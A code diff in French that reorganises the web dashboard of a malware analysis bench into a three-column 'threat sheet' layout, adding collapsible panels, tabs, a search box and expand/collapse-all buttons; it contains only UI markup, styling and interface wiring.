@@ -69,9 +69,7 @@
   .pan{border:1px solid var(--trait);border-radius:12px;padding:10px 12px;background:rgba(10,22,46,.6);min-width:0;display:grid;gap:8px;align-content:start}
   .pan h3{margin:0;font-size:.88rem;font-weight:700;display:flex;flex-wrap:wrap;align-items:baseline;gap:4px 10px} .pan h3 i,.pli h3 i{font-style:normal;font-weight:500;color:var(--faible);font-size:.68rem;margin-left:auto}
   .filtres{display:flex;flex-wrap:wrap;gap:6px} .filtres button{min-height:36px;padding:0 10px;font-size:.82rem}
-  .liste{display:flex;flex-direction:column;gap:0;border-top:1px solid rgba(86,150,255,.12)}
-  .liste button{display:grid;gap:4px;width:100%;text-align:left;border:0;border-bottom:1px solid rgba(86,150,255,.12);border-radius:0;background:transparent;padding:8px 6px;min-height:44px;flex:none}
-  .liste button:hover{background:rgba(41,182,246,.07)} .liste button[aria-current="true"]{background:rgba(41,182,246,.16)}
+  .liste{display:grid;gap:7px}
   .l1{display:flex;justify-content:space-between;gap:8px;font-size:.78rem;color:var(--doux)} .l2{font-size:.88rem;overflow-wrap:anywhere}
   .badges{display:flex;flex-wrap:wrap;gap:4px} .b{border-radius:6px;padding:1px 6px;font-size:.72rem;border:1px solid var(--trait)}
   .b.orange{color:var(--orange);border-color:rgba(255,159,28,.5)} .b.rouge{color:var(--rouge);border-color:rgba(255,77,94,.5)} .b.vert{color:var(--vert);border-color:rgba(46,204,113,.5)} .b.cyan{color:var(--cyan);border-color:rgba(41,182,246,.5)}
@@ -168,11 +166,32 @@
   .props{display:grid;gap:6px;max-height:360px;overflow:auto}
   .prop{border:1px solid var(--trait);border-radius:10px;padding:6px 10px;display:grid;gap:4px;font-size:.82rem}
   /* SBX Vivarium : bandeau vivant du pensionnaire (#4677) */
-  .bv{border:1px solid var(--trait2);border-radius:12px;padding:10px 12px;display:grid;gap:8px;background:linear-gradient(160deg,rgba(18,40,78,.6),rgba(8,18,38,.6))}
-  .bv.inerte{opacity:.8}
-  .bv-tete{display:flex;align-items:center;gap:8px 12px;flex-wrap:wrap}
-  .bv-tete .t{font-weight:700;display:flex;align-items:center;gap:6px}
-  .bv-tete .pas{margin-left:0} .bv-tete .pas:last-child{margin-left:auto}
+  /* Cartes-bandeau <details class="bv"> (#4690, même idiome que WAF Captures) : résumé replié de 3-4 lignes, détail au corps.
+     Sert au bandeau vivant (en tête) et à chaque passage de la liste ; l'état ouvert survit aux rafraîchissements. */
+  details.bv{border:1px solid var(--trait2);border-radius:12px;background:linear-gradient(160deg,rgba(18,40,78,.55),rgba(8,18,38,.55));overflow:hidden;min-width:0}
+  details.bv[open]{border-color:var(--cyan)} details.bv.sel{box-shadow:0 0 0 1px var(--cyan) inset;background:linear-gradient(160deg,rgba(41,182,246,.16),rgba(8,18,38,.55))}
+  details.bv.inerte{opacity:.8}
+  .bv-action{display:flex;flex-wrap:wrap;gap:8px;align-items:center;margin:-4px 0 0;font-size:.85rem}
+  .bv-action .etat{color:var(--doux)} .bv-action .etat b{color:var(--texte)}
+  .bv-action .sel-modele{background:#0b1627;color:var(--texte);border:1px solid var(--trait);border-radius:7px;padding:4px 8px;font:inherit;max-width:100%}
+  details.bv>summary{list-style:none;cursor:pointer;padding:9px 12px;display:grid;gap:4px;min-height:44px}
+  details.bv>summary::-webkit-details-marker{display:none}
+  details.bv .l1{display:flex;align-items:center;justify-content:flex-start;gap:6px 10px;flex-wrap:wrap;font-size:.88rem;color:var(--texte)}
+  details.bv .l1 .fam{font-weight:700;display:flex;align-items:center;gap:6px;min-width:0;overflow-wrap:anywhere}
+  details.bv .l1 .id{color:var(--doux);font-family:ui-monospace,"IBM Plex Mono",monospace;font-size:.76rem;font-weight:400}
+  details.bv .l1 .droite{margin-left:auto;display:flex;gap:5px;align-items:center;flex-wrap:wrap}
+  .bqe{display:inline-flex;gap:5px;align-items:center;border-radius:999px;padding:1px 8px;border:1px solid var(--trait2);font-size:.74rem;color:var(--doux);background:rgba(12,24,48,.6);white-space:nowrap}
+  .bqe.vert{border-color:rgba(46,204,113,.5);color:var(--vert)} .bqe.orange{border-color:rgba(255,159,28,.6);color:var(--orange)}
+  .bqe.rouge{border-color:rgba(255,77,94,.6);color:var(--rouge)} .bqe.cyan{border-color:rgba(41,182,246,.6);color:var(--cyan)}
+  .lf{display:flex;flex-wrap:wrap;gap:3px 8px;font-size:.82rem;align-items:baseline;min-width:0;overflow-wrap:anywhere}
+  .lf .k{color:var(--doux)} .lf b{font-weight:600}
+  .lf.att b{color:#ffb199} .lf.inf b{color:var(--orange)} .lf.mes b{color:var(--texte)}
+  .lf .dot{color:var(--doux);opacity:.55} .lf .cve{color:var(--orange);font-family:ui-monospace,monospace;font-size:.76rem}
+  .vide-l{color:var(--faible);font-size:.82rem;font-style:italic}
+  .ouvre{color:var(--doux);font-size:.74rem;opacity:.75}
+  .ouvre .fermer{display:none} details.bv[open]>summary .ouvre .ouvrir{display:none} details.bv[open]>summary .ouvre .fermer{display:inline}
+  details.bv>.corps{border-top:1px solid rgba(86,150,255,.18);padding:10px 12px;background:rgba(6,13,27,.5);display:grid;gap:8px;min-width:0}
+  details.bv>.corps>.voir{justify-self:start;min-height:36px;font-size:.8rem}
   .bv-faits{display:flex;flex-wrap:wrap;gap:6px;align-items:center}
   .bv-ech{display:grid;gap:8px}
   .bv-c2{border:1px solid var(--trait);border-radius:10px;padding:7px 9px;display:grid;gap:5px;background:rgba(18,40,78,.35)}
@@ -188,10 +207,38 @@
   details.pli>summary::before{content:'▸';color:var(--cyan);font-size:.8rem} details.pli[open]>summary::before{content:'▾'}
   details.pli>summary h3{margin:0;font-size:.88rem;font-weight:700;display:flex;flex:1;align-items:baseline;gap:4px 10px;min-width:0}
   details.pli>.pan,details.pli>.corps{margin:0 10px 10px} details.pli>.corps{display:grid;gap:10px}
+  /* Panneaux repliables (#4690) : <details class="pan">, fermés par défaut ; le titre et son compteur restent visibles. */
+  details.pan{display:block;align-self:start}
+  details.pan>summary{cursor:pointer;list-style:none;display:flex;align-items:center;gap:7px;min-height:36px;margin:-4px 0}
+  details.pan>summary::-webkit-details-marker{display:none}
+  details.pan>summary::before{content:'▸';color:var(--cyan);font-size:.8rem} details.pan[open]>summary::before{content:'▾'}
+  details.pan>summary h3,details.pan>summary .sous-t{flex:1;min-width:0}
+  details.pan>summary~*{margin-top:8px}
+  summary:focus-visible{outline:2px solid var(--cyan);outline-offset:2px;border-radius:8px}
   details.pli .pan{background:rgba(6,13,27,.45)}
   button.plus{min-height:32px;font-size:.76rem;justify-self:start;margin-top:4px}
   body.emb .grille.paire,body.emb .grille.deux,body.emb .colonnes{grid-template-columns:minmax(0,1fr)!important}
   body.emb .tuile-niv{grid-column:auto}
+  /* 0.33.0 (#4666) : fiche menace en trois colonnes ; se replie en une colonne sur un écran étroit */
+  .vv3{display:flex;flex-wrap:wrap;gap:12px;align-items:flex-start;margin-top:10px}
+  .vv-g{flex:1 1 300px;max-width:400px;min-width:0;display:grid;gap:10px}
+  .vv-c{flex:999 1 560px;min-width:0;display:grid;gap:10px}
+  .vv-d{flex:1 1 280px;max-width:380px;min-width:0;display:grid;gap:10px}
+  .vv-g .liste{max-height:none}
+  .cherche{display:grid;gap:4px;font-size:.76rem;color:var(--doux);margin:6px 0}
+  .cherche input{background:#0b1627;color:var(--texte);border:1px solid var(--trait);border-radius:8px;padding:8px 10px;font:inherit;font-size:.85rem;min-height:40px}
+  .fiche-origine{display:flex;flex-wrap:wrap;gap:6px;align-items:center;font-size:.78rem}
+  .fiche-origine .k{color:var(--doux);margin-right:2px}
+  .fiche-origine .o{border:1px solid var(--trait2);border-radius:8px;padding:4px 9px;background:rgba(12,24,48,.6);overflow-wrap:anywhere}
+  .fiche-origine .o.ch{border-color:rgba(41,182,246,.6);color:var(--cyan)}
+  .fiche-origine .fl{color:var(--faible)}
+  .fiche-actions{display:flex;flex-wrap:wrap;gap:8px}
+  .fiche-actions button{min-height:40px}
+  .onglets{display:flex;flex-wrap:wrap;gap:2px;border-bottom:1px solid var(--trait)}
+  .onglets button{border:0;border-bottom:2px solid transparent;border-radius:0;background:transparent;color:var(--doux);padding:9px 14px;min-height:42px}
+  .onglets button[aria-selected="true"]{color:var(--texte);border-bottom-color:var(--cyan)}
+  .onglet{display:grid;gap:10px;min-width:0}
+  .vv-d .bv-action{display:grid;gap:8px;margin:0}
   @media (prefers-reduced-motion:reduce){*{transition:none!important;animation:none!important}}
 </style>
 <body>
@@ -204,6 +251,8 @@
     <span class="pas p-gris" id="pEtat">—</span>
     <div class="droite">
       <span id="heure" data-i18n-attr="title:banc.heure.titre" title="Heure de la dernière lecture">—</span>
+      <button id="bToutDeplier" type="button" data-i18n="banc.b.deplier">Tout déplier</button>
+      <button id="bToutReplier" type="button" data-i18n="banc.b.replier">Tout replier</button>
       <button id="bRafraichir" type="button" data-i18n="banc.b.rafraichir">Rafraîchir</button>
       <button id="bPasser" class="prim" type="button" data-i18n="banc.b.passer" data-i18n-attr="title:banc.b.passer.titre" title="Demander un tour de file maintenant (administrateur)">Tour de file</button>
     </div>
@@ -216,11 +265,48 @@
     <span data-i18n="banc.conf.passer">Demander un tour de file maintenant ? Le banc tire un élément de la file de la box d'analyse et le rejoue dans un clone jetable.</span>
     <div class="actions"><button class="prim" id="confOui" type="button" data-i18n="banc.conf.oui">Confirmer</button><button id="confNon" type="button" data-i18n="banc.conf.non">Annuler</button></div>
   </div>
+
+  <!-- 0.33.0 (#4666) : page « fiche menace » en trois colonnes — menaces à gauche, fiche au centre, vivarium à droite.
+       Mêmes panneaux et mêmes ids qu'avant : seule leur place change ; rien n'est inventé. -->
+  <div class="vv3">
+  <nav class="vv-g" data-i18n-attr="aria-label:banc.vv3.menaces" aria-label="Menaces capturées">
+    <section class="pan">
+      <h3><span data-i18n="banc.p.passages">Passages</span> <i id="nPassages"></i></h3>
+      <label class="cherche"><span data-i18n="banc.f.cherche">Rechercher</span>
+        <input type="search" id="recherche" data-i18n-attr="placeholder:banc.f.cherche.ph" placeholder="famille, CVE, empreinte, décor…" autocomplete="off"></label>
+      <div class="filtres" role="group" data-i18n-attr="aria-label:banc.filtres.aria" aria-label="Filtrer les passages">
+        <button type="button" data-filtre="tous" aria-pressed="true" data-i18n="banc.f.tous">Tous</button>
+        <button type="button" data-filtre="echantillon" aria-pressed="false" data-i18n="banc.f.echantillons">Échantillons</button>
+        <button type="button" data-filtre="session" aria-pressed="false" data-i18n="banc.f.sessions">Sessions rejouées</button>
+        <button type="button" data-filtre="armable" aria-pressed="false" data-i18n="banc.f.armables">Armables</button>
+      </div>
+      <div class="liste" id="liste"></div>
+      <p class="note" data-i18n="banc.liste.note">Les 500 derniers passages. Le site de capture (gk2, gk1…) n'est pas transmis au banc : il n'est pas affiché.</p>
+    </section>
+  </nav>
+  <main class="vv-c">
+    <div class="fiche-origine" id="ficheOrigine" hidden></div>
+  <!-- Bandeau vivant du pensionnaire (#4677) : résumé condensé en tête ; détail par C2 et flux d'alertes au dépli (#4690) -->
+  <details class="bv" id="bandeauVivant" hidden></details>
+    <div class="fiche-actions" id="ficheActions" role="group" data-i18n-attr="aria-label:banc.fi.actions" aria-label="Actions sur ce passage">
+            <button id="bRejouer" class="prim" type="button" disabled data-i18n="banc.rejeu.b" data-i18n-attr="title:banc.rejeu.titre" title="Remettre cet échantillon en file de la box d'analyse : le prochain tour de file le rejoue (administrateur)">Rejouer ce passage</button>
+            <button id="dZip" type="button" data-i18n="banc.d.zip" data-i18n-attr="title:banc.d.zip.titre" title="Zip AES « infected » du passage : fichiers malveillants (administrateur)">Zip du passage</button>
+            <button id="dPdf" type="button" data-i18n="banc.d.pdf" data-i18n-attr="title:banc.d.pdf.titre" title="Rapport PDF du passage, 4 pages, adresses masquées (administrateur)">Rapport PDF</button>
+            <button id="dPcap" type="button" data-i18n="banc.d.pcap" data-i18n-attr="title:banc.d.pcap.titre" title="Capture brute, adresses en clair (administrateur)">flux.pcap</button>
+            <button id="dAnalyse" type="button" data-i18n="banc.d.analyse" data-i18n-attr="title:banc.d.analyse.titre" title="Analyse et scénario, adresses masquées">analyse.json</button>
+    </div>
   <div class="conf" id="confRejeu" hidden>
     <span data-i18n="banc.rejeu.conf">Remettre cet échantillon en file de la box d'analyse ? Le prochain tour de file le rejouera dans un clone jetable ; rien n'est lancé maintenant.</span>
     <div class="actions"><button class="prim" id="confRejeuOui" type="button" data-i18n="banc.conf.oui">Confirmer</button><button id="confRejeuNon" type="button" data-i18n="banc.conf.non">Annuler</button></div>
   </div>
-
+      <section class="impact" id="pImpact" hidden>
+        <div class="impact-haut">
+          <div><svg class="jauge" id="jauge" viewBox="0 0 150 92" role="img" data-i18n-attr="aria-label:banc.an.jauge" aria-label="Score d'agressivité"></svg></div>
+          <div><div class="verdict" id="verdict"></div><div class="verdict-s" id="verdictS"></div></div>
+        </div>
+        <div class="kpis" id="kpis"></div>
+        <div><div class="sous-t"><span data-i18n="banc.an.chrono">Activité réseau, seconde par seconde</span><span id="chronoInfo"></span></div><svg class="chrono" id="chrono" viewBox="0 0 600 64" preserveAspectRatio="none" aria-hidden="true"></svg></div>
+      </section>
   <!-- 0.22.1 (#4667) : une seule rangée de tuiles — activité 24 h, puis alertes du passage affiché par niveau -->
   <div class="tuiles" id="rangee" data-i18n-attr="aria-label:banc.t.titre" aria-label="Activité du banc, 24 heures">
     <div class="contenu" id="tuiles"></div>
@@ -236,91 +322,77 @@
     </div>
   </div>
 
-  <section class="pan" id="pChaine">
-    <h3><span data-i18n="banc.ch.titre">Chaîne d'attaque</span> <i id="chInfo"></i></h3>
-    <div class="chaine" id="chaine"></div>
-    <p class="note" data-i18n="banc.ch.note">Une phase n'est allumée que si une mesure du passage la prouve (technique ATT&amp;CK, fichier, exécution, échange) ; sinon elle reste grisée.</p>
-  </section>
-  <section class="pan" id="pMatrice">
-    <h3><span data-i18n="banc.mx.titre">Matrice ATT&amp;CK</span> <i id="mxInfo"></i></h3>
-    <div class="matrice" id="matrice"></div>
-  </section>
-
+    <div class="onglets" role="tablist" data-i18n-attr="aria-label:banc.og.aria" aria-label="Détail du passage">
+      <button type="button" role="tab" data-ong="dlg" aria-selected="true" data-i18n="banc.og.dialogues">Dialogues</button>
+      <button type="button" role="tab" data-ong="chg" aria-selected="false" data-i18n="banc.og.charges">Charges</button>
+      <button type="button" role="tab" data-ong="rap" aria-selected="false" data-i18n="banc.og.rapport">Rapport complet</button>
+      <button type="button" role="tab" data-ong="lec" aria-selected="false" data-i18n="banc.og.lecteur">Lecteur et rejeu</button>
+    </div>
+    <div class="onglet" role="tabpanel" data-onglet="dlg">
   <div class="grille paire">
-    <section class="pan">
-      <h3><span data-i18n="banc.p.passages">Passages</span> <i id="nPassages"></i></h3>
-      <div class="filtres" role="group" data-i18n-attr="aria-label:banc.filtres.aria" aria-label="Filtrer les passages">
-        <button type="button" data-filtre="tous" aria-pressed="true" data-i18n="banc.f.tous">Tous</button>
-        <button type="button" data-filtre="echantillon" aria-pressed="false" data-i18n="banc.f.echantillons">Échantillons</button>
-        <button type="button" data-filtre="session" aria-pressed="false" data-i18n="banc.f.sessions">Sessions rejouées</button>
-      </div>
-      <div class="liste" id="liste"></div>
-      <p class="note" data-i18n="banc.liste.note">Les 500 derniers passages. Le site de capture (gk2, gk1…) n'est pas transmis au banc : il n'est pas affiché.</p>
-    </section>
-    <section class="pan" id="pFamille">
-      <h3><span data-i18n="banc.fa.titre">Famille / échantillon</span> <i id="faInfo"></i></h3>
-      <dl class="fiche" id="famille"></dl>
-    </section>
-  </div>
-
-  <div class="grille paire">
-    <section class="pan" id="pDialogue">
-      <h3><span data-i18n="banc.p.dialogue">Échanges C2</span> <i id="dInfo"></i></h3>
+    <details class="pan" id="pDialogue" open>
+      <summary><h3><span data-i18n="banc.p.dialogue">Échanges C2</span> <i id="dInfo"></i></h3></summary>
       <div class="dlg" id="dialogue"></div>
       <p class="note" data-i18n="banc.dlg.note">⬆️ le robot parle au C2 (relayé par Tor) · ⬇️ le C2 répond au robot · 🛑 ordre capté par le puits, jamais sorti. Adresses masquées ; l'intégralité du dialogue est dans le zip du passage.</p>
-    </section>
-    <section class="pan" id="pVictime">
-      <h3><span data-i18n="banc.vi.titre">Dans la victime</span> <i id="viInfo"></i></h3>
+    </details>
+    <details class="pan" id="pVictime" open>
+      <summary><h3><span data-i18n="banc.vi.titre">Dans la victime</span> <i id="viInfo"></i></h3></summary>
       <div class="voies" id="victime"></div>
-    </section>
+    </details>
   </div>
 
-  <section class="pan" id="pAlertes">
-    <h3><span data-i18n="banc.al.titre">Alertes détaillées</span> <i id="alInfo"></i></h3>
-    <table class="tab"><thead><tr><th data-i18n="banc.al.col.niveau">Niveau</th><th data-i18n="banc.al.col.type">Type</th><th data-i18n="banc.al.col.preuve">Preuve</th><th data-i18n="banc.al.col.t">T+</th></tr></thead><tbody id="alertesD"></tbody></table>
-  </section>
-
-  <!-- Repliés par défaut : lecteur, analyse, attaques et ports, agents, vivarium, relais -->
   <details class="pli">
-    <summary><h3 data-i18n="banc.pli.lecteur">Lecteur et rejeu du passage</h3></summary>
-    <section class="pan" id="lecteur">
-      <div class="lecteur">
-        <div class="titre"><b id="lTitre" data-i18n="banc.l.choisir">Choisir un passage</b><small id="lDetail"></small></div>
-        <div class="commandes">
-          <button id="bPrec" type="button" data-i18n-attr="aria-label:banc.l.prec;title:banc.l.prec" aria-label="Étape précédente" title="Étape précédente">⏮</button>
-          <button id="bLire" class="prim" type="button">▶</button>
-          <button id="bSuiv" type="button" data-i18n-attr="aria-label:banc.l.suiv;title:banc.l.suiv" aria-label="Étape suivante" title="Étape suivante">⏭</button>
-          <span class="pas p-rouge pouls" id="pDirect" hidden>—</span>
-        </div>
-      </div>
-      <div class="frise" id="frise"></div>
-      <div class="colonnes">
-        <div style="display:grid;gap:6px;align-content:start;min-width:0">
-          <div class="sous-t"><span data-i18n="banc.l.etapes">Étapes du scénario</span><span id="nEtapes"></span></div>
-          <div class="etapes" id="etapes"></div>
-        </div>
-        <div style="display:grid;gap:6px;align-content:start;min-width:0">
-          <div class="sous-t"><span data-i18n="banc.l.strace">Appels système (strace)</span><span id="stInfo"></span></div>
-          <pre class="strace" id="strace" tabindex="0"></pre>
-          <div class="liens"><button id="bSuite" type="button" hidden data-i18n="banc.l.suite">Lire la suite du strace</button></div>
-          <div class="sous-t"><span data-i18n="banc.l.sortie">Sortie de la charge</span><span id="soInfo"></span></div>
-          <pre class="sortie" id="sortie" tabindex="0"></pre>
-        </div>
-      </div>
+    <summary><h3><span data-i18n="banc.p.agents">Agents observés par le puits</span> <i id="agInfo"></i></h3></summary>
+    <section class="pan" id="pAgents">
+      <table class="tab"><thead><tr><th data-i18n="banc.ag.col.agent">Agent</th><th data-i18n="banc.ag.col.appels">Appels</th><th data-i18n="banc.ag.col.periode">Contacts</th></tr></thead><tbody id="agents"></tbody></table>
+      <p class="note" data-i18n="banc.ag.note">Robots reconnus par les adaptateurs du puits (iothunt, DHT de Mozi) : réponses inertes, rien relayé. Adresses masquées.</p>
     </section>
+  </details>
+
+    </div>
+    <div class="onglet" role="tabpanel" data-onglet="chg" hidden>
+  <details class="pan" id="pFamille" open>
+      <summary><h3><span data-i18n="banc.fa.titre">Famille / échantillon</span> <i id="faInfo"></i></h3></summary>
+      <dl class="fiche" id="famille"></dl>
+    </details>
+  <details class="pli">
+    <summary><h3 data-i18n="banc.pli.ports">Attaques de la charge, contacts par port et fichiers</h3></summary>
+    <div class="corps grille paire">
+      <section class="pan">
+        <h3><span data-i18n="banc.p.attaques">Attaques de la charge</span> <i id="aInfo"></i></h3>
+        <div class="barres" id="attaques"></div>
+      </section>
+      <section class="pan">
+        <h3><span data-i18n="banc.p.ports">Contacts par port</span> <i id="cInfo"></i></h3>
+        <div class="ports" id="ports"></div>
+        <div class="pied">
+          <div id="fichiers"></div>
+          <div id="issue"></div>
+        </div>
+      </section>
+    </div>
+  </details>
+
+    </div>
+    <div class="onglet" role="tabpanel" data-onglet="rap" hidden>
+  <details class="pan" id="pChaine" open>
+    <summary><h3><span data-i18n="banc.ch.titre">Chaîne d'attaque</span> <i id="chInfo"></i></h3></summary>
+    <div class="chaine" id="chaine"></div>
+    <p class="note" data-i18n="banc.ch.note">Une phase n'est allumée que si une mesure du passage la prouve (technique ATT&amp;CK, fichier, exécution, échange) ; sinon elle reste grisée.</p>
+  </details>
+  <details class="pan" id="pMatrice" open>
+    <summary><h3><span data-i18n="banc.mx.titre">Matrice ATT&amp;CK</span> <i id="mxInfo"></i></h3></summary>
+    <div class="matrice" id="matrice"></div>
+  </details>
+
+  <details class="pan" id="pAlertes" open>
+    <summary><h3><span data-i18n="banc.al.titre">Alertes détaillées</span> <i id="alInfo"></i></h3></summary>
+    <table class="tab"><thead><tr><th data-i18n="banc.al.col.niveau">Niveau</th><th data-i18n="banc.al.col.type">Type</th><th data-i18n="banc.al.col.preuve">Preuve</th><th data-i18n="banc.al.col.t">T+</th></tr></thead><tbody id="alertesD"></tbody></table>
   </details>
 
   <details class="pli">
     <summary><h3 data-i18n="banc.pli.analyse">Analyse du passage</h3></summary>
     <div class="corps">
-      <section class="impact" id="pImpact" hidden>
-        <div class="impact-haut">
-          <div><svg class="jauge" id="jauge" viewBox="0 0 150 92" role="img" data-i18n-attr="aria-label:banc.an.jauge" aria-label="Score d'agressivité"></svg></div>
-          <div><div class="verdict" id="verdict"></div><div class="verdict-s" id="verdictS"></div></div>
-        </div>
-        <div class="kpis" id="kpis"></div>
-        <div><div class="sous-t"><span data-i18n="banc.an.chrono">Activité réseau, seconde par seconde</span><span id="chronoInfo"></span></div><svg class="chrono" id="chrono" viewBox="0 0 600 64" preserveAspectRatio="none" aria-hidden="true"></svg></div>
-      </section>
       <div class="grille paire" id="pAnalyste" hidden>
         <section class="pan">
           <h3><span data-i18n="banc.an.exploits">Exploits identifiés</span> <i id="exInfo"></i></h3>
@@ -338,50 +410,59 @@
     </div>
   </details>
 
-  <details class="pli">
-    <summary><h3 data-i18n="banc.pli.ports">Attaques de la charge, contacts par port et fichiers</h3></summary>
-    <div class="corps grille paire">
-      <section class="pan">
-        <h3><span data-i18n="banc.p.attaques">Attaques de la charge</span> <i id="aInfo"></i></h3>
-        <div class="barres" id="attaques"></div>
-      </section>
-      <section class="pan">
-        <h3><span data-i18n="banc.p.ports">Contacts par port</span> <i id="cInfo"></i></h3>
-        <div class="ports" id="ports"></div>
-        <div class="pied">
-          <div id="fichiers"></div>
-          <div id="issue"></div>
-          <div class="liens">
-            <button id="dZip" type="button" data-i18n="banc.d.zip" data-i18n-attr="title:banc.d.zip.titre" title="Zip AES « infected » du passage : fichiers malveillants (administrateur)">Zip du passage</button>
-            <button id="dPdf" type="button" data-i18n="banc.d.pdf" data-i18n-attr="title:banc.d.pdf.titre" title="Rapport PDF du passage, 4 pages, adresses masquées (administrateur)">Rapport PDF</button>
-            <button id="dPcap" type="button" data-i18n="banc.d.pcap" data-i18n-attr="title:banc.d.pcap.titre" title="Capture brute, adresses en clair (administrateur)">flux.pcap</button>
-            <button id="bRejouer" type="button" disabled data-i18n="banc.rejeu.b" data-i18n-attr="title:banc.rejeu.titre" title="Remettre cet échantillon en file de la box d'analyse : le prochain tour de file le rejoue (administrateur)">Rejouer ce passage</button>
-            <button id="dAnalyse" type="button" data-i18n="banc.d.analyse" data-i18n-attr="title:banc.d.analyse.titre" title="Analyse et scénario, adresses masquées">analyse.json</button>
-          </div>
-        </div>
-      </section>
     </div>
-  </details>
-
+    <div class="onglet" role="tabpanel" data-onglet="lec" hidden>
   <details class="pli">
-    <summary><h3><span data-i18n="banc.p.agents">Agents observés par le puits</span> <i id="agInfo"></i></h3></summary>
-    <section class="pan" id="pAgents">
-      <table class="tab"><thead><tr><th data-i18n="banc.ag.col.agent">Agent</th><th data-i18n="banc.ag.col.appels">Appels</th><th data-i18n="banc.ag.col.periode">Contacts</th></tr></thead><tbody id="agents"></tbody></table>
-      <p class="note" data-i18n="banc.ag.note">Robots reconnus par les adaptateurs du puits (iothunt, DHT de Mozi) : réponses inertes, rien relayé. Adresses masquées.</p>
+    <summary><h3 data-i18n="banc.pli.lecteur">Lecteur et rejeu du passage</h3></summary>
+    <section class="pan" id="lecteur">
+      <div class="lecteur">
+        <div class="titre"><b id="lTitre" data-i18n="banc.l.choisir">Choisir un passage</b><small id="lDetail"></small></div>
+        <div class="commandes">
+          <button id="bPrec" type="button" data-i18n-attr="aria-label:banc.l.prec;title:banc.l.prec" aria-label="Étape précédente" title="Étape précédente">⏮</button>
+          <button id="bLire" class="prim" type="button">▶</button>
+          <button id="bSuiv" type="button" data-i18n-attr="aria-label:banc.l.suiv;title:banc.l.suiv" aria-label="Étape suivante" title="Étape suivante">⏭</button>
+          <span class="pas p-rouge pouls" id="pDirect" hidden>—</span>
+        </div>
+      </div>
+      <div class="frise" id="frise"></div>
+      <div class="colonnes">
+        <details class="pan" id="plEtapes">
+          <summary><span class="sous-t"><span data-i18n="banc.l.etapes">Étapes du scénario</span><span id="nEtapes"></span></span></summary>
+          <div class="etapes" id="etapes"></div>
+        </details>
+        <div style="display:grid;gap:6px;align-content:start;min-width:0">
+          <details class="pan" id="plStrace">
+            <summary><span class="sous-t"><span data-i18n="banc.l.strace">Appels système (strace)</span><span id="stInfo"></span></span></summary>
+            <pre class="strace" id="strace" tabindex="0"></pre>
+            <div class="liens"><button id="bSuite" type="button" hidden data-i18n="banc.l.suite">Lire la suite du strace</button></div>
+          </details>
+          <details class="pan" id="plSortie">
+            <summary><span class="sous-t"><span data-i18n="banc.l.sortie">Sortie de la charge</span><span id="soInfo"></span></span></summary>
+            <pre class="sortie" id="sortie" tabindex="0"></pre>
+          </details>
+        </div>
+      </div>
     </section>
   </details>
 
-  <details class="pli">
-    <summary><h3><span data-i18n="banc.vv.titre">Vivarium</span> <i id="vvInfo"></i></h3></summary>
-    <section class="pan" id="pVivarium">
-      <div class="bv" id="bandeauVivant" hidden></div>
-      <div class="pension" id="pension"></div>
-      <div class="sous-t"><span data-i18n="banc.vv.propositions">Propositions de permanence</span><span id="vvN"></span></div>
-      <div class="props" id="propositions"></div>
+    </div>
+  </main>
+  <aside class="vv-d" data-i18n-attr="aria-label:banc.vv3.vivarium" aria-label="Vivarium et DeviceLab">
+    <section class="pan">
+      <h3 data-i18n="banc.vv3.pens">Pensionnaire et DeviceLab</h3>
+      <div class="bv-action" id="bvAction" hidden></div>
       <div class="conf" id="confPension" hidden>
         <span id="confPensionTxt"></span>
         <div class="actions"><button class="prim" id="confPensionOui" type="button" data-i18n="banc.conf.oui">Confirmer</button><button id="confPensionNon" type="button" data-i18n="banc.conf.non">Annuler</button></div>
       </div>
+      <p class="note" data-i18n="banc.vv3.pens.note">Le modèle de device émulé est proposé d'après l'architecture et les ports du passage. Adhésion DHT et relais de collecte : sur le pensionnaire armé seulement, chacun confirmé et audité.</p>
+    </section>
+  <details class="pli" open>
+    <summary><h3><span data-i18n="banc.vv.titre">Vivarium</span> <i id="vvInfo"></i></h3></summary>
+    <section class="pan" id="pVivarium">
+      <div class="pension" id="pension"></div>
+      <div class="sous-t"><span data-i18n="banc.vv.propositions">Propositions de permanence</span><span id="vvN"></span></div>
+      <div class="props" id="propositions"></div>
       <div class="note" id="vvDernier"></div>
       <p class="note" data-i18n="banc.vv.note">Un seul pensionnaire à la fois. Armer ou retirer dépose une demande, appliquée par le service root du banc après confirmation.</p>
     </section>
@@ -406,6 +487,8 @@
       </section>
     </div>
   </details>
+  </aside>
+  </div>
 </div>
 </div>
 </div>
@@ -448,7 +531,12 @@
       bt.addEventListener('click',function(){OUVERT[id]=!OUVERT[id];plier(id,max);hauteur();});}
     k.forEach(function(e,i){e.hidden=!o&&i>=max&&e.getAttribute('aria-current')!=='true';});
     bt.hidden=n<=max;bt.textContent=o?T("banc.plier.reduire","Réduire"):T("banc.plier.tout","Voir tout ({n})",{n:nb(n)});}
-  document.querySelectorAll('details.pli').forEach(function(d){d.addEventListener('toggle',function(){hauteur();});});
+  document.querySelectorAll('details.pli,details.pan').forEach(function(d){d.addEventListener('toggle',function(){hauteur();});});
+  // Tout déplier / tout replier (#4690) : panneaux, repliés et cartes-bandeau ; chaque <details> émet son toggle
+  // (les cartes de passage y notent leur état, que les rafraîchissements restaurent).
+  function toutOuvrir(o){[].forEach.call(document.querySelectorAll('#cadre details.pan,#cadre details.pli,#cadre details.bv'),function(d){if(!d.hidden)d.open=o;});}
+  el('bToutDeplier').addEventListener('click',function(){toutOuvrir(true);});
+  el('bToutReplier').addEventListener('click',function(){toutOuvrir(false);});
   var noeud=(/(?:^|\.)(gk\d+)(?:\.|$)/.exec(location.hostname)||[])[1];
   el('marque').textContent=noeud?T("banc.titre.noeud","Labo d'analyses — banc {noeud}",{noeud:noeud}):T("banc.titre","Labo d'analyses — banc");
 
@@ -507,30 +595,80 @@
     if(p.type==='session')return T("banc.titre.session","Session {decor} — {n} étapes",{decor:p.decor||p.arch||'?',n:nb(p.etapes)})+
       (p.sessions>1?T("banc.titre.chaine"," · chaîne de {k} sessions",{k:p.sessions}):'');
     return T("banc.titre.echantillon","Échantillon {arch} — {sha}…",{arch:p.arch||'?',sha:String(p.sha256||'').slice(0,12)});}
+  // Carte-bandeau par passage (#4690) : <details class="bv"> replié (identité, attaque, infection, mesures + badges),
+  // corps = badges détaillés, fiche et bouton d'affichage. Rien n'est inventé : seuls les champs de /passages servent.
+  // L'état ouvert est gardé par identifiant (CARTES) : la liste est reconstruite à chaque lecture sans rien refermer.
+  var CARTES={};
+  function dot(){return h('span','dot','·');}
+  function lfLigne(cls,k,b){var d=h('div','lf'+(cls?' '+cls:''));add(d,h('span','k',k+' :'));if(b!=null)d.appendChild(h('b',null,b));return d;}
